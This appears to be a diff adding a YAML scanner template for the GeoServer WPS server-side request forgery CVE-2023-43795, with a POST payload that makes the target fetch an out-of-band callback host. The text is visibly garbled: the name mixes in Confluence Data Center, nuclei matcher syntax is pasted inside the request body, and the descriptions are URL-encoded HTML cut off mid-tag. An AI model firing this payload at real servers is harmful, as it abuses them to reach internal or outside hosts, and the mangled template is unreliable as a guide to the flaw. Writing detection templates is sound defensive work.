@@ -1,0 +1,117 @@
+Id:
+VulnIde: 'vuln-Tss-4030'
+Name: 'Confluence Data CenterGeoServer ssrf（CVE-2023-43795）'
+CVEId: 'CVE-2023-43795'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: '/{{path}}'
+    Headers: |-
+      Content-Type: application/xml
+    PostData: |-
+      <?xml version="1.0" encoding="UTF-8"?>
+      <wps:Execute version="1.0.0" service="WPS"
+      xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"
+      xmlns="http://www.opengis.net/wps/1.0.0"
+      xmlns:wfs="http://www.opengis.net/wfs"
+      xmlns:wps="http://www.opengis.net/wps/1.0.0"
+      xmlns:ows="http://www.opengis.net/ows/1.1"
+      xmlns:gml="http://www.opengis.net/gml"
+      xmlns:ogc="http://www.opengis.net/ogc"
+      xmlns:wcs="http://www.opengis.net/wcs/1.1.1"
+      xmlns:xlink="http://www.w3.org/1999/xlink"
+      xsi:schemaLocation="http://www.opengis.net/wps/1.0.0 http://schemas.opengis.net/wps/1.0.0/wpsAll.xsd">
+      <ows:Identifier>JTS:area</ows:Identifier>
+      <wps:DataInputs>
+      <wps:Input>
+      <ows:Identifier>geom</ows:Identifier>
+      <wps:Reference mimeType="application/json" xlink:href="https://{{oast}}" method="GET">
+      <wps:Header key="{{string}}" value="{{value}}"/>
+      </wps:Reference>
+      </wps:Input>
+      </wps:DataInputs>
+      <wps:ResponseForm>
+      <wps:RawDataOutput>
+      <ows:Identifier>result</ows:Identifier>
+      </wps:RawDataOutput>
+      </wps:ResponseForm>
+      </wps:Execute>
+      payloads:
+      path:
+      - /wms
+      - /geoserver/wms
+      stop-at-first-match: true
+      matchers:
+      - type: dsl
+      dsl:
+      - contains(interactsh_protocol, 'http')
+      - contains_all(to_lower(interactsh_request), '{{string}}','{{value}}')
+      - status_code == 200
+      condition: and%3C/pre%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      dnslog
+      oob
+      lark
+      feishu
+      webhook
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-918'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Confluence Data CenterGeoServer ssrf（CVE-2023-43795）
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="qOoAi" id="qOoAi"%3E%3Cspan data-lake-id="uf30ef7da" id="uf30ef7da"%3E环境搭建%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u94528e32" id="u94528e32"%3E%3Cspan data-lake-id="ucfc3aaf5" id="ucfc3aaf5"%3E下载插件 %3C/span%3E%3Ca href="https://sourceforge.net/projects/geoserver/files/GeoServer/2.22.1/extensions/geoserver-2.22.1-wps-plugin.zip/download" target="_blank" data-lake-id="uef931945" id="uef931945"%3E%3Cspan data-lake-id="u52cbca6a" id="u52cbca6a"%3Ehttps://sourceforge.net/projects/geoserver/files/GeoServer/2.22.1/extensions/geoserver-2.22.1-wps-plugin.zip/download%3C/span%3E%3C/a%3E%3C/p%3E%3Cp data-lake-id="u48048425" id="u48048425"%3E%3Cspan data-lake-id="u25657737" id="u25657737"%3E解压后文件结构为如下%3C/span%3E%3C/p%3E%3Cp data-lake-id="uc437e9b2" id="uc437e9b2"%3E
+  %3Cimg src="/ueditor/php/upload/image/20240411/1712805760925983.png" title="GeoServer ssrf（CVE-2023-43795）" alt="1711200992957-1f99ef54-78ef-4acd-81d0-df0593e52408.png"%3E%3C/img%3E
+  %3C/p%3E%3Cp data-lake-id="
+  
+  【判定依据】目标发起外连或返回探测特征即判定。
+  【语料来源】xsssql（xsssql/aid-2224）
+Solution: |-
+  限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102224
+  https://github.com/geoserver/geoserver-history/blob/master/doc/en/user/source/restconfig/rest-config-examples/rest-config-examples-curl.rst
+  https://github.com/geoserver/geoserver/security/advisories/GHSA-5pr3-m5hm-9956
+  https://nvd.nist.gov/vuln/detail/CVE-2023-43795
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Confluence Data CenterGeoServer ssrf（CVE-2023-43795）
+    Description: |
+      【语料描述】Confluence Data CenterGeoServer ssrf（CVE-2023-43795）
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch3 data-lake-id="qOoAi" id="qOoAi"%3E%3Cspan data-lake-id="uf30ef7da" id="uf30ef7da"%3E环境搭建%3C/span%3E%3C/h3%3E%3Cp data-lake-id="u94528e32" id="u94528e32"%3E%3Cspan data-lake-id="ucfc3aaf5" id="ucfc3aaf5"%3E下载插件 %3C/span%3E%3Ca href="https://sourceforge.net/projects/geoserver/files/GeoServer/2.22.1/extensions/geoserver-2.22.1-wps-plugin.zip/download" target="_blank" data-lake-id="uef931945" id="uef931945"%3E%3Cspan data-lake-id="u52cbca6a" id="u52cbca6a"%3Ehttps://sourceforge.net/projects/geoserver/files/GeoServer/2.22.1/extensions/geoserver-2.22.1-wps-plugin.zip/download%3C/span%3E%3C/a%3E%3C/p%3E%3Cp data-lake-id="u48048425" id="u48048425"%3E%3Cspan data-lake-id="u25657737" id="u25657737"%3E解压后文件结构为如下%3C/span%3E%3C/p%3E%3Cp data-lake-id="uc437e9b2" id="uc437e9b2"%3E
+      %3Cimg src="/ueditor/php/upload/image/20240411/1712805760925983.png" title="GeoServer ssrf（CVE-2023-43795）" alt="1711200992957-1f99ef54-78ef-4acd-81d0-df0593e52408.png"%3E%3C/img%3E
+      %3C/p%3E%3Cp data-lake-id="
+      
+      【判定依据】目标发起外连或返回探测特征即判定。
+      【语料来源】xsssql（xsssql/aid-2224）
+    Solution: |
+      限制服务端可访问的目标与协议，禁用 file/gopher 等危险协议，出口侧限制主动外连。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Server-Side Request Forgery (xsssql aid-2224)
+    Description: |
+      [Corpus] Server-Side Request Forgery in the component described by the article (aid-2224). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Restrict server-side destinations and protocols, block dangerous schemes such as file/gopher, and limit outbound egress.
+    AffectedProducts: ""
